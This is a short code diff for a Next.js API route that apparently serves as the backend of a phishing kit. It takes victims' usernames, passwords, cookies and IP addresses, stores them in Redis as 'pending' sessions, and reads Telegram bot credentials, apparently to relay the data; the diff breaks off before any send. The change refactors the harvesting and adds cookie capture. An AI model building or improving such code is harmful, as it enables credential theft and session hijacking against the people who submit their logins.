@@ -1,16 +1,15 @@
 import { NextResponse } from 'next/server';
-
-// Global session store (in-memory for demonstration)
-// In production Next.js apps, this would use Redis or a database
-export const sessions: Record<string, any> = {};
+import { redis } from '@/app/lib/redis';
 
 export async function POST(request: Request) {
   try {
-    const body = await request.json();
-    const { username, password, cookies, ip } = body;
+    const { username, password, cookies, ip } = await request.json();
     
     const sessionId = 'sess_' + Math.random().toString(36).substring(2, 10);
-    sessions[sessionId] = { username, password, ip, status: 'pending' };
+    const sessionData = { username, password, cookies, ip, status: 'pending' };
+
+    // Save to Redis (expires in 3600 seconds / 1 hour)
+    await redis.set(`session:${sessionId}`, JSON.stringify(sessionData), { ex: 3600 });
 
     const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
     const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
